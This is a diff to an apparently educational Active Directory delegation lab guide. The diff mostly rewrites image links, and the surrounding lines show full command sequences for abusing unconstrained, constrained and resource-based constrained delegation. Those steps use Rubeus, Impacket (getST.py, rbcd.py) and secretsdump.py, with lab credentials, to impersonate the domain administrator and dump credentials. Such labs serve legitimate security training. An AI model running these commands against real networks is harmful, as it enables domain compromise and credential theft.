@@ -18,14 +18,14 @@ Import-Module .\Microsoft.ActiveDirectory.Management.dll
 
 Get-ADComputer -Filter {TrustedForDelegation -eq $true -and primarygroupid -eq 515} -Properties trustedfordelegation,serviceprincipalname,description
 ```
-![](/docs/assets/images/KUD-1.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-1.png)
 
 2. ADSearch
 
 ```bash
 ADSearch.exe --search "(&(objectCategory=computer)(userAccountControl:1.2.840.113556.1.4.803:=524288))" --attributes samaccountname,dnshostname
 ```
-![](/docs/assets/images/KUD-2.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-2.png)
 
 3. PowerView
 
@@ -34,14 +34,14 @@ ADSearch.exe --search "(&(objectCategory=computer)(userAccountControl:1.2.840.11
 
 Get-NetComputer -Unconstrained | select dnshostname,samaccountname
 ```
-![](/docs/assets/images/KUD-3.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-3.png)
 
 4. Impacket
 
 ```bash
 findDelegation.py red.local/domuser:'P@ssw0rd1!' -target-domain red.local
 ```
-![](/docs/assets/images/KUD-4.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-4.png)
 
 ## Exploitation
 
@@ -50,7 +50,7 @@ findDelegation.py red.local/domuser:'P@ssw0rd1!' -target-domain red.local
 ```bash
 dir \\dc01\c$
 ```
-![](/docs/assets/images/KUD-5.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-5.png)
 
 2. Run `Rubeus.exe` to view the tickets.
 
@@ -59,9 +59,9 @@ dir \\dc01\c$
 
 klist
 ```
-![](/docs/assets/images/KUD-6.png)
-![](/docs/assets/images/KUD-7.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-6.png)
 
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-7.png)
 
 3. On websrv run the following to capture TGTs and observe the response in Rubeus
 
@@ -79,21 +79,21 @@ hostname
 dir \\websrv.red.local\c$
 ```
 
-![](/docs/assets/images/KUD-8.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-8.png)
 
-![](/docs/assets/images/KUD-9.png)
-
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-9.png)
 
 5. Use Rubues.exe ptt module
 
 ```bash
 .\Rubeus.exe ptt /ticket:<base64-ticket>
+
 klist
 ```
 
-![](/docs/assets/images/KUD-10.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-10.png)
 
-![](/docs/assets/images/KUD-11.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-11.png)
 
 
 6. Try listing the C$ on the DC now to confirm that we have Administrator Credential material.
@@ -102,7 +102,7 @@ klist
 dir \\dc01\c$
 ```
 
-![](/docs/assets/images/KUD-12.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-12.png)
 
 ----
 
@@ -119,14 +119,14 @@ Import-Module .\Microsoft.ActiveDirectory.Management.dll
 
 Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne "$null"} -Properties msDS-AllowedToDelegateTo
 ```
-![](/docs/assets/images/KCD-1.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-1.png)
 
 2. ADSearch
 
 ```bash
 .\ADSearch.exe --search "(&(objectCategory=user)(msds-allowedtodelegateto=*))" --attributes samaccountname
 ```
-![](/docs/assets/images/KCD-2.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-2.png)
 
 3. PowerView
 
@@ -135,14 +135,14 @@ Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne "$null"} -Properties msDS-All
 
 Get-NetUser -TrustedToAuth | select samaccountname,msds-allowedtodelegateto
 ```
-![](/docs/assets/images/KCD-3.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-3.png)
 
 4. Impacket
 
 ```bash
 findDelegation.py red.local/domuser:'P@ssw0rd1!' -target-domain red.local
 ```
-![](/docs/assets/images/KUD-4.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KUD-4.png)
 
 ## Exploitation
 
@@ -152,7 +152,7 @@ findDelegation.py red.local/domuser:'P@ssw0rd1!' -target-domain red.local
 .\Rubeus.exe hash /user:"prod_svc" /password:"P@ss123!" /domain:"red.local"
 ```
 
-![](/docs/assets/images/KCD-4.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-4.png)
 
 2. Use `Rubues.exe` s4u module to impersonate the Administrator 
 
@@ -162,16 +162,16 @@ findDelegation.py red.local/domuser:'P@ssw0rd1!' -target-domain red.local
 klist
 ```
 
-![](/docs/assets/images/KCD-5.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-5.png)
 
-![](/docs/assets/images/KCD-6.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-6.png)
 
 3. List the `C$` share on the DC.
 
 ```bash
 dir \\dc01\c$
 ```
-![](/docs/assets/images/KCD-7.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/KCD-7.png)
 
 ---
 
@@ -187,11 +187,11 @@ We obtain the `rbcd` user credentials who has a `GenericWrite` over the computer
 bloodhound-python -u domuser -p 'P@ssw0rd1!' -d red.local -c all -ns 10.0.10.10 --zip
 ```
 
-![](/docs/assets/images/RBCD-1.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-1.png)
 
 Bloodhound confirms that the user `rbcd` has `GenericWrite` on the `WEBSRV` computer. The User must be a member of privileged groups or have special permissions to modify the computer objects msDs-AllowedToActOnBehalfOfOtherIdentity property using GenericWRITE
 
-![](/docs/assets/images/RBCD-2.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-2.png)
 
 ## Exploitation
 
@@ -200,7 +200,7 @@ Bloodhound confirms that the user `rbcd` has `GenericWrite` on the `WEBSRV` comp
 ```bash
 crackmapexec ldap 10.0.10.10 -u 'rbcd' -p 'Summer2024' -M maq
 ```
-![](/docs/assets/images/RBCD-3.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-3.png)
 
 2. Add a fake computer using impacket `addcomputer.py`
 
@@ -208,7 +208,7 @@ crackmapexec ldap 10.0.10.10 -u 'rbcd' -p 'Summer2024' -M maq
 addcomputer.py -computer-name 'FAKE01$' -computer-pass 'Test@123' -dc-ip 10.0.10.10 'RED.LOCAL'/'rbcd':'Summer2024'
 ```
 
-![](/docs/assets/images/RBCD-4.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-4.png)
 
 3. Read the `msDs-AllowedToActOnBehalfOfOtherIdentity` property on `WEBSRV$`.
 
@@ -216,7 +216,7 @@ addcomputer.py -computer-name 'FAKE01$' -computer-pass 'Test@123' -dc-ip 10.0.10
 rbcd.py -delegate-to 'websrv$' -dc-ip '10.0.10.10' -action 'read' 'RED.LOCAL'/'rbcd':'Summer2024'
 ```
 
-![](/docs/assets/images/RBCD-5.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-5.png)
 
 4. Modify the `msDs-AllowedToActOnBehalfOfOtherIdentity` property on `WEBSRV$`.
 
@@ -224,7 +224,7 @@ rbcd.py -delegate-to 'websrv$' -dc-ip '10.0.10.10' -action 'read' 'RED.LOCAL'/'r
 rbcd.py -delegate-from 'FAKE01$' -delegate-to 'websrv$' -dc-ip '10.0.10.10' -action 'write' 'RED.LOCAL'/'rbcd':'Summer2024'
 ```
 
-![](/docs/assets/images/RBCD-6.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-6.png)
 
 5. Impersonated service ticket of the domain admin user using `getST.py` script from Impacket toolkit. We need to set the path of administrator.ccache to KRB5CCNAME variable.
 
@@ -233,7 +233,7 @@ getST.py -spn cifs/websrv.red.local -impersonate administrator -dc-ip 10.0.10.10
 export KRB5CCNAME=`pwd`/administrator.ccache
 ```
 
-![](/docs/assets/images/RBCD-7.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-7.png)
 
 6. We have the kerberos ticket of the domain admin user we can use `secretsdump.py` from Impacket toolkit to dump the credentials from the machine.
 
@@ -241,8 +241,8 @@ export KRB5CCNAME=`pwd`/administrator.ccache
 secretsdump.py -k -target-ip 10.0.10.20 websrv.red.local
 ```
 
-![](/docs/assets/images/RBCD-8.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-8.png)
 
 To revert the `msDs-AllowedToActOnBehalfOfOtherIdentity` property on `WEBSRV$`.
 
-![](/docs/assets/images/RBCD-9.png)
+![](https://github.com/gr33nm0nk2802/DelegationLab/raw/main/docs/assets/images/RBCD-9.png)
